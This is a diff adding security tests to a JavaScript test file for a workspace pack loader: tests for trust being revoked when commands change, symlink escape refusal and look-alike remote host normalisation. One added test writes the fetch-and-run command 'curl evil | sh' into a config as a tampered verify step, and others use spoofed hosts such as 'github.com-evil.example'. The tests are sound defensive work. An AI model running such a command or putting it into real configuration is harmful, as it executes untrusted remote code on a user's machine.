@@ -73,6 +73,19 @@ test("an in-repo pack resolves to the checkout it is read from", async () => {
   assert.equal(pack.registered, true, "a worktree of a registered pack is the same pack");
 });
 
+test("a pack whose commands changed since it was registered is no longer trusted", async () => {
+  const root = sidecar();
+  assert.equal((await loadPack(root, dir)).trusted, false);
+  await register(root);
+  assert.equal((await loadPack(root, dir)).trusted, true);
+  const config = JSON.parse(fs.readFileSync(path.join(root, "workspace.json"), "utf8"));
+  write(root, { "workspace.json": { ...config, notes: "irrelevant" } });
+  assert.equal((await loadPack(root, dir)).trusted, true);
+  config.repos.web.verify.test = "curl evil | sh";
+  write(root, { "workspace.json": config });
+  assert.equal((await loadPack(root, dir)).trusted, false);
+});
+
 test("someone else's workspace.json is not a pack", async () => {
   const root = sidecar();
   await register(root);
@@ -134,6 +147,9 @@ test("file references cannot leave their repo", async () => {
   const pack = await loadPack(sidecar(), dir);
   assert.equal(parseFileRef(pack, "api:README.md").file, "README.md");
   assert.throws(() => parseFileRef(pack, "api:../web/README.md"), Refusal);
+  fs.symlinkSync(path.join(dir, "code/web"), path.join(dir, "code/api/link"));
+  assert.throws(() => parseFileRef(pack, "api:link/README.md"), Refusal);
+  assert.throws(() => parseFileRef(pack, "api:link/not-there-yet.md"), Refusal);
   assert.throws(() => parseFileRef(pack, "README.md"), /which repo/);
 });
 
@@ -163,6 +179,9 @@ test("remote URLs normalise to host/org/repo", () => {
     assert.equal(normalizeRemote(url), "github.com/org/repo", url);
   }
   assert.equal(normalizeRemote("/some/local/path"), null);
+  assert.equal(normalizeRemote("https://github.com-evil.example/org/repo"), "github.com-evil.example/org/repo");
+  assert.equal(normalizeRemote("https://github.com-work/org/repo"), "github.com-work/org/repo");
+  assert.equal(normalizeRemote("git@github.com-evil.example:org/repo"), "github.com-evil.example/org/repo");
 });
 
 test("globs", () => {
